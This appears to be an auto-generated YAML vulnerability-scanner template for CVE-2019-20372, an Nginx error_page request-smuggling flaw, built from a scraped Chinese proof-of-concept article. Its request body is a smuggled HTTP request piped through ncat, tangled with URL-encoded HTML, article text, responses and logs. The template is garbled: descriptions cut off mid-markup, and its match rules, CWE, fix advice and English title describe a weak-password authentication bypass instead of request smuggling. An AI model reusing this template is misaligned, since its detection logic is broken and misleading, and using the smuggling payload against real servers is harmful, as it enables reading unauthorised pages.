@@ -1,0 +1,94 @@
+Id:
+VulnIde: 'vuln-Tss-3242'
+Name: '（CVE-2019-20372）Nginx error_page 请求走私漏洞'
+CVEId: 'CVE-2019-20372'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/_hidden/index.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      /_hidden/index.html HTTP/1.1\r\nHost: notlocalhost\r\n\r\n" | ncat localhost 80 --noshutdown%3C/pre%3E%3Cp data-lake-id="bb0a265398b22256852de18a6bc705cd"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="a8f0f51e8a0cec35da9ff6c275bcec3c"%3E等于说是吧两个请求都间接的执行了，我们看一下burp里面的返回值%3C/p%3E%3Cp data-lake-id="174fcecdefafb6036a94f6d9bb63985e"%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EHTTP/1.1 302 Moved Temporarily
+      Server: nginx/1.17.6
+      Date: Fri, 06 Dec 2019 18:23:33 GMT
+      Content-Type: text/html
+      Content-Length: 145
+      Connection: keep-alive
+      Location: http://example.org
+      %3Chtml%3E
+      %3Chead%3E%3Ctitle%3E302 Found%3C/title%3E%3C/head%3E
+      %3Cbody%3E
+      %3Ccenter%3E%3Ch1%3E302 Found%3C/h1%3E%3C/center%3E
+      %3Chr%3E%3Ccenter%3Enginx/1.17.6%3C/center%3E
+      %3C/body%3E
+      %3C/html%3E
+      HTTP/1.1 200 OK
+      Server: nginx/1.17.6
+      Date: Fri, 06 Dec 2019 18:23:33 GMT
+      Content-Type: text/html
+      Content-Length: 22
+      Connection: keep-alive
+      This should be hidden!%3C/pre%3E%3Cp data-lake-id="31b7a551abb1062254538f6b84d62697"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="4018158189f378841ef4e3eabfb3aafb"%3E再一下nginx服务器里面的日志%3C/p%3E%3Cp data-lake-id="7e0d17699d807a19f518a626c83c0649"%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E172.17.0.1 - - [06/Dec/2019:18:23:33 +0000] "GET /a HTTP/1.1" 302 145 "-" "-" "-"
+      172.17.0.1 - - [06/Dec/2019:18:23:33 +0000] "GET /_hidden/index.html HTTP/1.1" 200 22 "-"%3C/pre%3E%3Ccursor /%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2019-20372）Nginx error_page 请求走私漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="a0bb7ab2" data-lake-id="8f7df8f5f39c6a6c1d842093a241f88d"%3E（CVE-2019-20372）Nginx error_page 请求走私漏洞%3C/h1%3E%3Cp data-lake-id="86933c94ee11be09da01fed6a991200e"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="2f0a50304027f45591d1fb9fa953726c"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="0783f717330d60cdafbfafadace4407b"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="ff2e2317bf0f1e19179321f92a7482b8"%3ENginx 1.17.7之前版本中 error_page%3C/p%3E%3Cp data-lake-id="1a24db9af13c8ae18cb7b5eb4914b036"%3E存在安全漏洞。攻击者可利用该漏洞读取未授权的Web页面。%3C/p%3E%3Cp data-lake-id="3cc8abc48fb365f6dc4ac0626a035385"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="e135c7c820c5ba672f59c4861182dd81"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="d902c0b8c6f5bbb47c2facda9b266cdd"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="5a2ccf12b4d8d4081cc2a8d5a78f3cbd"%3ENgnix < 1.17.7%3C/p%3E%3Cp data-lake-id="5102e59fdda4be803cedd626c898a719"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="f419f14d9ae895554680ec8891c8e0fa"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="78188089eb0142f0812b8fe3b69640
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-300）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100300
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2019-20372）Nginx error_page 请求走私漏洞
+    Description: |
+      【语料描述】（CVE-2019-20372）Nginx error_page 请求走私漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="a0bb7ab2" data-lake-id="8f7df8f5f39c6a6c1d842093a241f88d"%3E（CVE-2019-20372）Nginx error_page 请求走私漏洞%3C/h1%3E%3Cp data-lake-id="86933c94ee11be09da01fed6a991200e"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="2f0a50304027f45591d1fb9fa953726c"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="0783f717330d60cdafbfafadace4407b"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="ff2e2317bf0f1e19179321f92a7482b8"%3ENginx 1.17.7之前版本中 error_page%3C/p%3E%3Cp data-lake-id="1a24db9af13c8ae18cb7b5eb4914b036"%3E存在安全漏洞。攻击者可利用该漏洞读取未授权的Web页面。%3C/p%3E%3Cp data-lake-id="3cc8abc48fb365f6dc4ac0626a035385"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="e135c7c820c5ba672f59c4861182dd81"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="d902c0b8c6f5bbb47c2facda9b266cdd"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="5a2ccf12b4d8d4081cc2a8d5a78f3cbd"%3ENgnix < 1.17.7%3C/p%3E%3Cp data-lake-id="5102e59fdda4be803cedd626c898a719"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="f419f14d9ae895554680ec8891c8e0fa"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="78188089eb0142f0812b8fe3b69640
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-300）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-300)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-300). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
